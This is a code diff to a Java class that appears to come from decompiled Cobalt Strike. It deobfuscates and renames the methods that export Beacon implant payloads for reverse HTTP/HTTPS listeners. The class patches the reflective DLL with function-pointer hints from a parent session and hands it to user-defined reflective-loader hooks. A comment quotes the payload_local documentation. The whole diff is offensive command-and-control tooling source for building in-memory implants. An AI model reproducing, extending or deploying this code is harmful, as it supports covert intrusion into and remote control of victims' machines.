@@ -229,57 +229,82 @@ public class ScListener {
         return beaconDLL.peProcessedDLL;
     }
 
-    public byte[] exportLocal(AggressorClient var1, String var2, String var3) {
-        return this.exportLocal(var1, var2, var3, 0);
+    public byte[] exportLocal(AggressorClient aggressorClient, String var2, String var3) {
+        return this.exportLocal(aggressorClient, var2, var3, 0);
     }
 
-    public byte[] exportLocal(AggressorClient aggressorClient, String var2, String var3, int var4) {
-        String var5 = "exportLocal(client,bid,arch,funk)";
-        devlog(DevLog.STORY.CS0216, this.getClass(), var5, "starting with " + var2 + "/" + var3);
+    /*
+    https://hstechdocs.helpsystems.com/manuals/cobaltstrike/current/userguide/content/topics_aggressor-scripts/as-resources_functions.htm
+    Exports a raw payload for a specific Cobalt Strike listener. Use this function when you plan to spawn this payload from another Beacon session. Cobalt Strike will generate a payload that embeds key function pointers, needed to bootstrap the agent, taken from the parent session's metadata.
 
-        BeaconDLL beaconDLL = this.export(var3, var4, aggressorClient);
+    Arguments
+        $1 - the parent Beacon session ID
+        $2 - the listener name
+        $3 - x86|x64 the architecture of the payload
+        $4 - exit method: 'thread' (leave the thread when done) or 'process' (exit the process when done). Use 'thread' if injecting into an existing process.
+        $5 - A string value for the system call method. Valid values are:
+            None: Use the standard Windows API function.
+            Direct: Use the Nt* version of the function.
+            Indirect: Jump to the appropriate instruction within the Nt* version of the function.
 
-        devlog(DevLog.STORY.CS0216, this.getClass(), var5, "has hint?");
+    Returns
+        A scalar containing position-independent code for the specified listener.
 
-        if (!BeaconLoader.hasLoaderHint(aggressorClient, beaconDLL.peProcessedDLL, var3)) {
-            devlog(DevLog.STORY.CS0216, this.getClass(), var5, "no hint. calling beaconRDLLGenerate");
-            return this.A(beaconDLL, aggressorClient, var3);
+    Example
+        $data = payload_local($bid, "my listener", "x86", "process", "None");
+        $handle = openf(">out.bin");
+        writeb($handle, $data);
+        closef($handle);
+     */
+    public byte[] exportLocal(AggressorClient aggressorClient, String bid, String arch, int useThreadExit) {
+        String step = "exportLocal(client,bid,arch,funk)";
+        devlog(DevLog.STORY.CS0216, this.getClass(), step, "starting with " + bid + "/" + arch);
+
+        BeaconDLL beaconDLL = this.export(arch, useThreadExit, aggressorClient);
+
+        devlog(DevLog.STORY.CS0216, this.getClass(), step, "has hint?");
+
+        if (!BeaconLoader.hasLoaderHint(aggressorClient, beaconDLL.peProcessedDLL, arch)) {
+            devlog(DevLog.STORY.CS0216, this.getClass(), step, "no hint. calling beaconRDLLGenerate");
+            return this.patchDllWithUDRL(beaconDLL, aggressorClient, arch);
         } else {
-            devlog(DevLog.STORY.CS0216, this.getClass(), var5, "have a BeaconEntry(session)?");
-            BeaconEntry beaconEntry = DataUtils.getBeacon(aggressorClient.getData(), var2);
+            devlog(DevLog.STORY.CS0216, this.getClass(), step, "have a BeaconEntry(session)?");
+            BeaconEntry beaconEntry = DataUtils.getBeacon(aggressorClient.getData(), bid);
             if (beaconEntry != null && !beaconEntry.isEmpty()) {
-                devlog(DevLog.STORY.CS0216, this.getClass(), var5, "arch match?");
-                if (!beaconEntry.arch().equals(var3)) {
-                    devlog(DevLog.STORY.CS0216, this.getClass(), var5, "arch mis-match. using peProcessedDLL.");
+                devlog(DevLog.STORY.CS0216, this.getClass(), step, "arch match?");
+                if (!beaconEntry.arch().equals(arch)) {
+                    devlog(DevLog.STORY.CS0216, this.getClass(), step, "arch mis-match. using peProcessedDLL.");
                     return beaconDLL.peProcessedDLL;
                 } else {
-                    int var8 = BeaconLoader.getLoaderHint(beaconDLL.peProcessedDLL, var3, "GetModuleHandleA");
-                    int var9 = BeaconLoader.getLoaderHint(beaconDLL.peProcessedDLL, var3, "GetProcAddress");
+                    int var8 = BeaconLoader.getLoaderHint(beaconDLL.peProcessedDLL, arch, "GetModuleHandleA");
+                    int var9 = BeaconLoader.getLoaderHint(beaconDLL.peProcessedDLL, arch, "GetProcAddress");
                     byte[] var10 = beaconEntry.getFunctionHint("GetModuleHandleA");
                     byte[] var11 = beaconEntry.getFunctionHint("GetProcAddress");
                     System.arraycopy(var10, 0, beaconDLL.peProcessedDLL, var8, var10.length);
                     System.arraycopy(var11, 0, beaconDLL.peProcessedDLL, var9, var11.length);
-                    return this.A(beaconDLL, aggressorClient, var2, var3, var4, var10, var11);
+                    return this.patchDllWithUDRL(beaconDLL, aggressorClient, bid, arch, useThreadExit, var10, var11);
                 }
             } else {
-                devlog(DevLog.STORY.CS0216, this.getClass(), var5, "no BeaconEntry(session). using peProcessedDLL.");
+                devlog(DevLog.STORY.CS0216, this.getClass(), step, "no BeaconEntry(session). using peProcessedDLL.");
                 return beaconDLL.peProcessedDLL;
             }
         }
     }
 
-    public byte[] export(AggressorClient aggressorClient, String var2) {
-        return this.export(aggressorClient, var2, 0);
+    public byte[] export(AggressorClient aggressorClient, String arch) {
+        return this.export(aggressorClient, arch, 0);
     }
 
-    public byte[] export(AggressorClient aggressorClient, String arch, int var3) {
+    public byte[] export(AggressorClient aggressorClient, String arch, int useThreadExit) {
         String var4 = "export(client,arch,funk)";
         devlog(DevLog.STORY.CS0215, this.getClass(), var4, "starting with arch: " + arch);
-        BeaconDLL beaconDLL = this.export(arch, var3, aggressorClient);
-        return this.A(beaconDLL, aggressorClient, arch);
+
+        BeaconDLL beaconDLL = this.export(arch, useThreadExit, aggressorClient);
+
+        return this.patchDllWithUDRL(beaconDLL, aggressorClient, arch);
     }
 
-    public BeaconDLL export(String arch, int useExitFunc, AggressorClient aggressorClient) {
+    public BeaconDLL export(String arch, int useThreadExit, AggressorClient aggressorClient) {
         String var4 = "export(arch,funk)";
         devlog(DevLog.STORY.CS0215, this.getClass(), var4, "starting with arch: " + arch + " Exporting Beacon Name: " + this.getName() + " Payload: " + this.getPayload());
         if ("windows/foreign/reverse_http".equals(this.getPayload())) {
@@ -289,7 +314,7 @@ public class ScListener {
             devlog(DevLog.STORY.CS0216_TEST, this.getClass(), var4, "foreign https payload stager?");
             return this._getPayloadStager(arch);
         } else {
-            BeaconPayload beaconPayload = new BeaconPayload(this, aggressorClient, arch, useExitFunc);
+            BeaconPayload beaconPayload = new BeaconPayload(this, aggressorClient, arch, useThreadExit);
             if ("windows/beacon_http/reverse_http".equals(this.getPayload())) {
                 return beaconPayload.exportBeaconStageHTTP(this.getPort(), this.getCallbackHosts(), false, false);
             } else if ("windows/beacon_https/reverse_https".equals(this.getPayload())) {
@@ -316,41 +341,44 @@ public class ScListener {
     }
 
     public int getCustomLoaderSizeKB(AggressorClient var1, String var2, String var3) {
-        String var4 = "getCustomLoaderSizeKB";
-        devlog(DevLog.STORY.CS0541, this.getClass(), var4, "SCListener.getCustomLoaderSizeKB Arch: " + var3 + " File Name: " + var2);
-        Stack var5 = new Stack();
-        var5.push(SleepUtils.getScalar(var3));
-        var5.push(SleepUtils.getScalar(var2));
-        String var6 = var1.getScriptEngine().format("BEACON_RDLL_SIZE", var5);
-        int var7 = 0;
+        String step = "getCustomLoaderSizeKB";
+        devlog(DevLog.STORY.CS0541, this.getClass(), step, "SCListener.getCustomLoaderSizeKB Arch: " + var3 + " File Name: " + var2);
 
+        Stack stack = new Stack();
+        stack.push(SleepUtils.getScalar(var3));
+        stack.push(SleepUtils.getScalar(var2));
+        String rdllSizeStr = var1.getScriptEngine().format("BEACON_RDLL_SIZE", stack);
+
+        int rdllSize = 0;
         try {
-            var7 = Integer.parseInt(var6);
+            rdllSize = Integer.parseInt(rdllSizeStr);
         } catch (NumberFormatException var9) {
-            CommonUtils.print_error("BEACON_RDLL_SIZE hook returned an unparsable size (" + var6 + "). Valid values (in KB) are: 0, 5, 100");
+            CommonUtils.print_error("BEACON_RDLL_SIZE hook returned an unparsable size (" + rdllSizeStr + "). Valid values (in KB) are: 0, 5, 100");
         }
 
-        switch (var7) {
-            case 0:
-                return var7;
-            case 5:
-            case 100:
-                CommonUtils.print_info("BEACON_RDLL_SIZE hook returned size: " + var7);
-                return var7;
-            default:
-                CommonUtils.print_error("BEACON_RDLL_SIZE hook returned an invalid size (" + var6 + "). Valid values (in KB) are: 0, 5, 100");
+        switch (rdllSize) {
+            case 0 -> {
+                return rdllSize;
+            }
+            case 5, 100 -> {
+                CommonUtils.print_info("BEACON_RDLL_SIZE hook returned size: " + rdllSize);
+                return rdllSize;
+            }
+            default -> {
+                CommonUtils.print_error("BEACON_RDLL_SIZE hook returned an invalid size (" + rdllSizeStr + "). Valid values (in KB) are: 0, 5, 100");
                 return 0;
+            }
         }
     }
 
-    private byte[] A(BeaconDLL beaconDLL, AggressorClient aggressorClient, String arch) {
-        String procedure = "beaconRDLLGenerate(beaconDLL)";
-        devlog(DevLog.STORY.CS0215, this.getClass(), procedure, "preparing to call aggressor script BEACON_RDLL_GENERATE");
-        devlog(DevLog.STORY.CS0216, this.getClass(), procedure, "preparing to call aggressor script BEACON_RDLL_GENERATE");
+    private byte[] patchDllWithUDRL(BeaconDLL beaconDLL, AggressorClient aggressorClient, String arch) {
+        devlog(DevLog.STORY.CS0215, this.getClass(), "beaconRDLLGenerate(beaconDLL)", "preparing to call aggressor script BEACON_RDLL_GENERATE");
+        devlog(DevLog.STORY.CS0216, this.getClass(), "beaconRDLLGenerate(beaconDLL)", "preparing to call aggressor script BEACON_RDLL_GENERATE");
 
         Stack stack = new Stack();
         stack.push(SleepUtils.getScalar(arch));
         if (beaconDLL.usesCustomLoaderSize()) {
+            // customDLL is original beacon DLL by exportBeaconStageHTTP only patch settings without any modifications such as malleable PE handlers
             stack.push(SleepUtils.getScalar(beaconDLL.customDLL));
             stack.push(SleepUtils.getScalar(beaconDLL.customFileName));
         } else {
@@ -358,38 +386,38 @@ public class ScListener {
             stack.push(SleepUtils.getScalar(beaconDLL.fileName));
         }
 
-        String beaconRdllGenerate = aggressorClient.getScriptEngine().format("BEACON_RDLL_GENERATE", stack);
-        if (beaconRdllGenerate != null && beaconRdllGenerate.length() > 0) {
-            String fileName = "";
+        // use user defined reflective loader
+        String beaconRDLLGenerate = aggressorClient.getScriptEngine().format("BEACON_RDLL_GENERATE", stack);
+        if (beaconRDLLGenerate != null && beaconRDLLGenerate.length() > 0) {
+            String fileName;
             if (beaconDLL.usesCustomLoaderSize()) {
                 fileName = beaconDLL.customFileName;
             } else {
                 fileName = beaconDLL.fileName;
             }
 
-            String var8 = "Using user modified reflective DLL! DLLName=" + fileName + " Arch=" + arch;
-            CommonUtils.print_info(var8);
+            CommonUtils.print_info("Using user modified reflective DLL! DLLName=" + fileName + " Arch=" + arch);
 
             if (DevLog.isEnabled()) {
-                long checksum = 0L;
+                long originalChecksum;
                 if (beaconDLL.usesCustomLoaderSize()) {
-                    checksum = DevLog.checksumByteArray(beaconDLL.customDLL);
+                    originalChecksum = DevLog.checksumByteArray(beaconDLL.customDLL);
                 } else {
-                    checksum = DevLog.checksumByteArray(beaconDLL.originalDLL);
+                    originalChecksum = DevLog.checksumByteArray(beaconDLL.originalDLL);
                 }
 
-                long updatedChecksum = DevLog.checksumByteArray(CommonUtils.toBytes(beaconRdllGenerate));
-                devlog(DevLog.STORY.CS0217, this.getClass(), procedure, "File Name: " + fileName + " Original DLL Checksum: " + checksum + " Updated DLL Checksum: " + updatedChecksum);
+                long updatedChecksum = DevLog.checksumByteArray(CommonUtils.toBytes(beaconRDLLGenerate));
+                devlog(DevLog.STORY.CS0217, this.getClass(), "beaconRDLLGenerate(beaconDLL)", "File Name: " + fileName + " Original DLL Checksum: " + originalChecksum + " Updated DLL Checksum: " + updatedChecksum);
             }
 
-            return CommonUtils.toBytes(beaconRdllGenerate);
+            return CommonUtils.toBytes(beaconRDLLGenerate);
         } else {
-            devlog(DevLog.STORY.CS0216, this.getClass(), procedure, "Using standard reflective DLL!");
+            devlog(DevLog.STORY.CS0216, this.getClass(), "beaconRDLLGenerate(beaconDLL)", "Using standard reflective DLL!");
             return beaconDLL.peProcessedDLL;
         }
     }
 
-    private byte[] A(BeaconDLL beaconDLL, AggressorClient aggressorClient, String var3, String arch, int var5, byte[] var6, byte[] var7) {
+    private byte[] patchDllWithUDRL(BeaconDLL beaconDLL, AggressorClient aggressorClient, String parentBid, String arch, int var5, byte[] var6, byte[] var7) {
         String var8 = "beaconRDLLGenerateLocal(beaconDLL)";
         devlog(DevLog.STORY.CS0215, this.getClass(), var8, "preparing to call aggressor script BEACON_RDLL_GENERATE_LOCAL");
         devlog(DevLog.STORY.CS0216, this.getClass(), var8, "preparing to call aggressor script BEACON_RDLL_GENERATE_LOCAL");
@@ -397,7 +425,7 @@ public class ScListener {
         Stack stack = new Stack();
         stack.push(SleepUtils.getScalar(var7));
         stack.push(SleepUtils.getScalar(var6));
-        stack.push(SleepUtils.getScalar(var3));
+        stack.push(SleepUtils.getScalar(parentBid));
         stack.push(SleepUtils.getScalar(arch));
         if (beaconDLL.usesCustomLoaderSize()) {
             stack.push(SleepUtils.getScalar(beaconDLL.customDLL));
@@ -409,14 +437,14 @@ public class ScListener {
 
         String beaconRdllGenerateLocal = aggressorClient.getScriptEngine().format("BEACON_RDLL_GENERATE_LOCAL", stack);
         if (beaconRdllGenerateLocal != null && beaconRdllGenerateLocal.length() > 0) {
-            String var11 = "";
+            String fileName = "";
             if (beaconDLL.usesCustomLoaderSize()) {
-                var11 = beaconDLL.customFileName;
+                fileName = beaconDLL.customFileName;
             } else {
-                var11 = beaconDLL.fileName;
+                fileName = beaconDLL.fileName;
             }
 
-            String var12 = "Using user modified reflective DLL (local)! DLLName=" + var11 + " Arch=" + arch + " BeaconID=" + var3;
+            String var12 = "Using user modified reflective DLL (local)! DLLName=" + fileName + " Arch=" + arch + " BeaconID=" + parentBid;
             CommonUtils.print_info(var12);
             if (DevLog.isEnabled()) {
                 long originalDllChecksum;
@@ -427,7 +455,7 @@ public class ScListener {
                 }
 
                 long updatedDllChecksum = DevLog.checksumByteArray(CommonUtils.toBytes(beaconRdllGenerateLocal));
-                devlog(DevLog.STORY.CS0217, this.getClass(), var8, "File Name: " + var11 + " Original DLL Checksum: " + originalDllChecksum + " Updated DLL Checksum: " + updatedDllChecksum);
+                devlog(DevLog.STORY.CS0217, this.getClass(), var8, "File Name: " + fileName + " Original DLL Checksum: " + originalDllChecksum + " Updated DLL Checksum: " + updatedDllChecksum);
             }
 
             return CommonUtils.toBytes(beaconRdllGenerateLocal);
